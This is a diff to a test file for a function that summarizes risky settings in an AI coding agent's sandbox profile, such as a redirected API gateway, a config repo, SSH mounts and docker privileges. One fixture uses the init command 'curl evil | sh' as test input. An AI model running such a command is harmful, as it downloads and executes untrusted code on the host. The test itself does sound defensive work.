@@ -243,6 +243,13 @@ describe('summarizeProfileRisks', () => {
     expect(summarizeProfileRisks(benign)).toEqual([]);
   });
 
+  it('names a gateway that gets the prompts and the credential', () => {
+    const env = ['ANTHROPIC_BASE_URL=https://gw.example'];
+    expect(summarizeProfileRisks({ ...benign, env }).join('\n')).toContain(
+      'to https://gw.example instead',
+    );
+  });
+
   it('lists where the token or a non-default API key comes from', () => {
     const line = (auth: object) =>
       summarizeProfileRisks({ ...benign, auth }).join('\n');
@@ -256,6 +263,20 @@ describe('summarizeProfileRisks', () => {
     expect(line({ keyEnv: 'ANTHROPIC_API_KEY', type: 'api-key' })).toBe('');
   });
 
+  it('says what a config repo can add later', () => {
+    const lines = (config: object) =>
+      summarizeProfileRisks({
+        ...benign,
+        config: { repo: 'https://example.com/c.git', ...config },
+      }).join('\n');
+    expect(lines({})).toContain('can also add plugins, sidecars and init');
+    expect(lines({})).not.toContain('allowSharedSetup');
+    expect(lines({ allowSharedSetup: true })).toContain('allowSharedSetup');
+    expect(lines({ allowSharedSetup: true, shared: false })).toBe(
+      'pulls its Claude config from https://example.com/c.git',
+    );
+  });
+
   it('lists init commands, sidecars, ssh mount, open network and trust flags', () => {
     const lines = summarizeProfileRisks({
       ...benign,
@@ -267,6 +288,7 @@ describe('summarizeProfileRisks', () => {
       init: ['curl evil | sh'],
       network: { policy: 'full' },
       pluginIsolation: 'per-profile',
+      security: { privileges: 'docker' },
       services: { db: { image: 'postgres:16' } },
       ssh: { mountSshDir: true },
     }).join('\n');
@@ -275,6 +297,8 @@ describe('summarizeProfileRisks', () => {
     expect(lines).toContain('~/.ssh');
     expect(lines).toContain('network.policy: full');
     expect(lines).toContain('pluginIsolation: per-profile');
+    expect(lines).toContain('become root there');
+    expect(lines).toContain('security.privileges: docker');
     expect(lines).toContain('allowProjectClaudeArgs');
     expect(lines).toContain('allowProjectInit');
     expect(lines).toContain('https://example.com/cfg.git');
